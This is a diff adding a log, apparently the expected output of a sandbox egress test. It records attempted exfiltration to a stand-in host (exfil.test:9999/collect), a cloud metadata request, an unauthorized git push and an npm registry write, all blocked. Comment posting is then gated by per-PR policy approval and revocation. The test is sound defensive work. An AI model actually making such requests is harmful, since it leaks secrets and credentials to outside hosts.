@@ -1,0 +1,28 @@
+## read
+CLONE ok PR.md
+h01-env-exfil.test.mjs
+FETCH GET https://api.github.com/repos/gomyway/test-elf-sandbox/branches/main status 403
+FETCH GET http://github.test:9999/repos/gomyway/test-elf-sandbox/pulls/7 status 200
+## attack
+curl: (7) Failed to connect to exfil.test port 9999 after 5 ms: Could not connect to server
+CURL exfil exit 7
+FETCH POST http://exfil.test:9999/collect BLOCKED EACCES
+fatal: could not read Username for 'https://github.com': Permission denied
+PUSH github.com exit 128
+FETCH POST https://github.com/gomyway/test-elf-sandbox.git/git-receive-pack BLOCKED EACCES
+FETCH POST https://api.github.com/repos/gomyway/test-elf-sandbox/issues/7/comments status 403
+FETCH GET http://169.254.169.254/latest/meta-data/ BLOCKED EACCES
+FETCH PUT https://registry.npmjs.org/-/user/org.couchdb.user:x BLOCKED EACCES
+## comment 7
+FETCH POST http://github.test:9999/repos/gomyway/test-elf-sandbox/issues/7/comments status 403
+## approve-pr elf1 7
+✓ Policy version 4 submitted (hash: 20a827fa524b)
+✓ Policy version 4 loaded (active version: 4)
+## comment 7
+FETCH POST http://github.test:9999/repos/gomyway/test-elf-sandbox/issues/7/comments status 200
+## comment 8
+FETCH POST http://github.test:9999/repos/gomyway/test-elf-sandbox/issues/8/comments status 403
+## approve-pr --revoke elf1 7
+✓ Policy version 5 loaded (active version: 5)
+## comment 7
+FETCH POST http://github.test:9999/repos/gomyway/test-elf-sandbox/issues/7/comments status 403
